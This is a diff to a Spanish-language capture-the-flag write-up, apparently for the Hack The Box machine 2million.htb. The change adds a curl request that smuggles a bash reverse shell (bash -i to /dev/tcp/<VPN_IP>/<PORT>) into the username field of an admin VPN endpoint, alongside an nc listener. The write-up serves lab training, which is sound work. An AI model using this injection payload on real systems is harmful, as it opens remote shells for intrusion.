@@ -108,7 +108,16 @@ En nuestra máquina atacante dejamos el listener preparado:
 nc -lvnp <PORT>
 ```
 
-En la petición al endpoint enviamos el payload de conexión inversa en el campo `username`, sustituyendo la IP y el puerto por los de nuestra sesión.
+Enviamos el payload en el campo `username`, sustituyendo la IP y el puerto por los de nuestra sesión:
+
+```bash
+curl -s -X POST http://2million.htb/api/v1/admin/vpn/generate \
+  -H "Cookie: PHPSESSID=<SESSION_COOKIE>" \
+  -H "Content-Type: application/json" \
+  --data-binary @- <<'JSON'
+{"username":"baphomet;bash -c 'bash -i >& /dev/tcp/<VPN_IP>/<PORT> 0>&1';"}
+JSON
+```
 
 Al recibir la conexión, comprobamos el usuario y estabilizamos la shell:
 
